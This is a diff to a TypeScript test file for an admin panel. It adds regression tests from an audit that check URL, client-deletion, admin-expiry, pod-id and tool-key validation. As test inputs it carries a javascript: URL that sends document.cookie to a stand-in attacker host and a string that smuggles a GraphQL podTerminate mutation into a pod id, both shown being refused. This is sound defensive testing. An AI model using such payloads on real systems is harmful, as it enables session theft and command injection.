@@ -17,15 +17,21 @@
  *    and target, and no row carries a password or a deploy token;
  *  - reads leave no row, a thrown refusal is logged and still thrown, and a table that lacks an
  *    owner-only action fails at load instead of leaving it delegable.
+ *
+ * And what the 2026-12-21 read of every action found (`docs/reports/2026-12-21-admin-actions.md`):
+ * a game card's URL is https or refused, a client that still has projects is not deleted, the
+ * last admin without an expiry date keeps none, a pod id is a pod id, and a tool key is a tool.
  */
 import { mock } from 'node:test';
 import { isActionFailure, isHttpError } from '@sveltejs/kit';
-import { argsOf, recordingDb } from './lib/recordingDb.ts';
+import { argsOf, recordingDb, type Answer } from './lib/recordingDb.ts';
 
 const DOC_SECRET = 'env-bootstrap-deploy-token-0123456789abcdef';
 process.env.EDITOR_DOC_SECRET = DOC_SECRET;
 
-const { db, log } = recordingDb();
+/** What the stand-in database answers; nothing unless a block below sets it. */
+let answer: Answer = () => [];
+const { db, log } = recordingDb((call) => answer(call));
 const roleWrites: string[] = [];
 
 const server = (path: string): string => new URL(`../src/lib/server/${path}`, import.meta.url).href;
@@ -77,10 +83,15 @@ async function post(
 	caller: Caller,
 	fields: Record<string, string> = {},
 ): Promise<Outcome> {
-	log.length = 0;
-	roleWrites.length = 0;
 	const body = new FormData();
 	for (const [k, v] of Object.entries(fields)) body.set(k, v);
+	return postForm(action, caller, body);
+}
+
+/** As {@link post}, for a form that repeats a field. */
+async function postForm(action: string, caller: Caller, body: FormData): Promise<Outcome> {
+	log.length = 0;
+	roleWrites.length = 0;
 	const event = {
 		request: new Request(`http://launcher.test/admin?/${action}`, { method: 'POST', body }),
 		locals: { user: caller },
@@ -250,6 +261,102 @@ for (const [action, fields] of REFUSED) {
 		thrown.includes('"setDeployToken"'),
 		true,
 	);
+}
+
+// ── The admin actions audit (2026-12-21): what each action now refuses ───────
+{
+	const selects = (rows: Record<string, unknown[]>): Answer => {
+		return (call) => (call.op === 'select' ? (rows[call.table] ?? []) : []);
+	};
+
+	// D1: a game card's URL is a link every user of the project can click.
+	const script = 'javascript:fetch(`//evil.example/?${document.cookie}`)';
+	const created = await post('createGame', OWNER, { key: 'g1', name: 'G1', url: script });
+	check(
+		'createGame refuses a URL that is not https',
+		created.kind === 'fail' && created.status,
+		400,
+	);
+	check('…and creates no card', otherQueries().includes('insert games'), false);
+	const plain = await post('createGame', OWNER, { key: 'g1', name: 'G1', url: '' });
+	check('createGame with no URL still fills the default one', plain.kind, 'ok');
+
+	answer = selects({ games: [{ key: 'g1' }] });
+	const set = await post('setGameUrl', OWNER, { key: 'g1', url: script });
+	check('setGameUrl refuses a URL that is not https', set.kind === 'fail' && set.status, 400);
+	check('…and writes nothing', otherQueries().includes('update games'), false);
+	const http = await post('setGameUrl', OWNER, { key: 'g1', url: 'http://games.test/g1/' });
+	check('setGameUrl refuses plain http', http.kind === 'fail' && http.status, 400);
+	const https = await post('setGameUrl', OWNER, { key: 'g1', url: 'https://games.test/g1/' });
+	check('setGameUrl takes an https URL', [https.kind, otherQueries().includes('update games')], ['ok', true]); // prettier-ignore
+	const cleared = await post('setGameUrl', OWNER, { key: 'g1', url: '' });
+	check('setGameUrl still clears the URL', cleared.kind, 'ok');
+
+	// D2: deleting a client must not unassign its projects from under their files.
+	answer = selects({
+		clients: [{ key: 'acme' }],
+		projects: [
+			{ key: 'p1', deletedAt: null },
+			{ key: 'p2', deletedAt: new Date(0) },
+		],
+	});
+	const kept = await post('deleteClient', OWNER, { key: 'acme' });
+	check('deleteClient refuses a client that still has projects', kept.kind === 'fail' && kept.status, 400); // prettier-ignore
+	check(
+		'…naming them, the deleted ones too',
+		kept.kind === 'fail' && String(kept.error).includes('p1, p2 (deleted)'),
+		true,
+	);
+	check('…and deletes nothing', otherQueries().includes('delete clients'), false);
+	answer = selects({ clients: [{ key: 'acme' }] });
+	const gone = await post('deleteClient', OWNER, { key: 'acme' });
+	check('deleteClient deletes a client with no project', [gone.kind, otherQueries().includes('delete clients')], ['ok', true]); // prettier-ignore
+
+	// D3: the only admin without an expiry date cannot be given one.
+	const nextYear = new Date(Date.now() + 365 * 86_400_000).toISOString();
+	answer = selects({ users: [{ id: OWNER.id, role: 'admin', active: true, expiresAt: null }] });
+	const lockout = await post('setExpiry', OWNER, { userId: OWNER.id, expiresAt: nextYear });
+	check('setExpiry refuses a future date on the only permanent admin', lockout.kind === 'fail' && lockout.status, 400); // prettier-ignore
+	check('…and writes nothing', otherQueries().includes('update users'), false);
+	const other = await post('setExpiry', OWNER, { userId: ARTIST.id, expiresAt: nextYear });
+	check('setExpiry still dates an account that is not an admin', [other.kind, otherQueries().includes('update users')], ['ok', true]); // prettier-ignore
+	answer = selects({
+		users: [
+			{ id: OWNER.id, role: 'admin', active: true, expiresAt: null },
+			{ id: 'u-admin2', role: 'admin', active: true, expiresAt: null },
+		],
+	});
+	const spare = await post('setExpiry', OWNER, { userId: 'u-admin2', expiresAt: nextYear });
+	check('setExpiry dates an admin while another has no date', spare.kind, 'ok');
+	const clear = await post('setExpiry', OWNER, { userId: OWNER.id, expiresAt: '' });
+	check('setExpiry always clears a date', clear.kind, 'ok');
+	answer = () => [];
+
+	// D4: a pod id goes into the RunPod API call and the pod's host name.
+	const { isValidRunpodPodId } = await import('../src/lib/server/appSettings.ts');
+	const injected = 'a"}) { id } podTerminate(input:{podId:"b';
+	check(
+		'a pod id is letters, digits, - and _',
+		['abc123def456xy', injected, 'evil.example/x?', 'a\nb', ''].map(isValidRunpodPodId),
+		[true, false, false, false, false],
+	);
+	const badPod = new FormData();
+	badPod.append('podId', 'abc123def456xy');
+	badPod.append('podId', injected);
+	const pods = await postForm('setRunpodPods', OWNER, badPod);
+	check('setRunpodPods refuses a list holding anything else', pods.kind === 'fail' && pods.status, 400); // prettier-ignore
+	check('…and saves nothing', otherQueries().includes('insert app_settings'), false);
+	const goodPod = new FormData();
+	goodPod.append('podId', 'abc123def456xy');
+	const saved = await postForm('setRunpodPods', OWNER, goodPod);
+	check('setRunpodPods saves a real id', [saved.kind, otherQueries().includes('insert app_settings')], ['ok', true]); // prettier-ignore
+
+	// D5: `TOOLS` is a plain object, so `TOOLS['constructor']` is truthy.
+	const proto = await post('setToolAccess', OWNER, { userId: ARTIST.id, toolKey: 'constructor', mode: 'grant' }); // prettier-ignore
+	check('setToolAccess refuses a key that is no tool', proto.kind === 'fail' && proto.status, 400);
+	check('…and writes no grant', otherQueries().includes('insert user_tool_access'), false);
+	const roleProto = await post('setRoleToolAccess', OWNER, { role: 'developer', toolKey: 'toString', mode: 'grant' }); // prettier-ignore
+	check('setRoleToolAccess refuses one too', [roleProto.kind === 'fail' && roleProto.status, roleWrites], [400, []]); // prettier-ignore
 }
 
 console.log();
